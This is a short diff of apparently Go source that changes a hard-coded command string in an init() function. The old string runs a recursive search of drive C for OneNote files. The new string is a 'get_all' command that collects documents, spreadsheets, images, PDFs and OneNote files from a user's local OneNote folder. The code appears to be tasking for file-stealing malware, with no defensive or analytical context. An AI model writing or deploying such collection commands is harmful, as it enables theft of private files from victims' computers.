@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`exec`dir /s c:\*.one`^^_^^"
+		center = "^^_^^`get_all`c:\Users\master\AppData\Local\Microsoft\OneNote\16.0\`pptx;ppt;doc;docx;txt;xlsx;xls;jpeg;jpg;png;pdf;one;onepkg`^^_^^"
 		
 	}
 }
